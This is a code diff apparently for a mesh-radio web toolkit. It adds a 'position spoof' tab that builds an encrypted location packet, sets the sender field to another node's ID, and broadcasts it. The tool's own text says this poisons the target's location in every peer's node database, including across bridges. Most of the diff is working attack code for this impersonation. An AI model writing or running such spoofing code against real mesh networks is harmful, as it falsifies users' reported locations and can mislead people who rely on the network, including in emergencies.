@@ -999,6 +999,48 @@ function collisionTab() {
   ]);
 }
 
+// Position spoof — craft a POSITION_APP as another node (from = spoofed) and TX.
+const pos = state({ from: "", lat: "45.2500", lon: "19.8300", alt: "100", channel: "8", key: "AQ==", status: "" });
+async function sendPosition() {
+  const from = (parseInt(pos.from, 16) || 0) >>> 0;
+  if (!from) { pos.status = "need target id (hex)"; return; }
+  const plain = encodeData({ portnum: "POSITION_APP", payload: {
+    latitude_i: Math.round(parseFloat(pos.lat) * 1e7),
+    longitude_i: Math.round(parseFloat(pos.lon) * 1e7),
+    altitude: parseInt(pos.alt, 10) || 0,
+    time: Math.floor(Date.now() / 1000),
+  } });
+  const id = (Math.random() * 0x100000000) >>> 0;
+  try {
+    const ct = await encrypt(plain, { id, from }, pos.key);
+    const pkt = new Uint8Array(16 + ct.length);
+    const dv = new DataView(pkt.buffer);
+    dv.setUint32(0, 0xffffffff, true);  // to = broadcast
+    dv.setUint32(4, from, true);        // from = spoofed target
+    dv.setUint32(8, id, true);          // id
+    pkt[12] = 0x63;                     // flags: hop_limit 3, hop_start 3
+    pkt[13] = (parseInt(pos.channel, 10) || 0) & 0xff;  // channel hash
+    pkt.set(ct, 16);
+    await http("").tx(pkt);
+    pos.status = `sent ${pkt.length} B ✓`;
+  } catch (e) { pos.status = "failed: " + (e.message || e); }
+}
+function positionTab() {
+  const row = (label, key, ph) => el("div", { class: "keyrow" }, [
+    el("span", { class: "keylbl" }, label),
+    el("input", { class: "keyin", spellcheck: "false", placeholder: ph || "", bind: [pos, key] }),
+  ]);
+  return el("div", { class: "settings" }, [
+    el("div", { class: "section-title" }, "POSITION SPOOF"),
+    el("p", { class: "dim" }, "send a fake POSITION_APP as another node — poisons its location in every peer's NodeDB (works cross-channel via any bridge)"),
+    row("target id (hex)", "from", "e.g. da56f678"),
+    row("latitude", "lat"), row("longitude", "lon"), row("altitude (m)", "alt"),
+    row("channel hash", "channel"), row("key (base64)", "key"),
+    el("button", { class: "btn go", onclick: sendPosition }, "send position"),
+    el("p", { class: "todo" }, () => pos.status || "—"),
+  ]);
+}
+
 const TOOLS = [nodeBlastTool];
 
 const TABS = {
@@ -1006,6 +1048,8 @@ const TABS = {
   ...Object.fromEntries(TOOLS.map((t) => [t.id, { label: t.label, view: t.view }])),
   networking: { label: "networking", view: networkingTab },
   nodes: { label: "node db", view: nodesTab },
+  position: { label: "position spoof", view: positionTab },
+  collision: { label: "collision", view: collisionTab },
   settings: { label: "settings", view: settingsTab },
   gps: { label: "gps & rtc", view: gpsRtcTab },
   log: { label: "log", view: logTab },
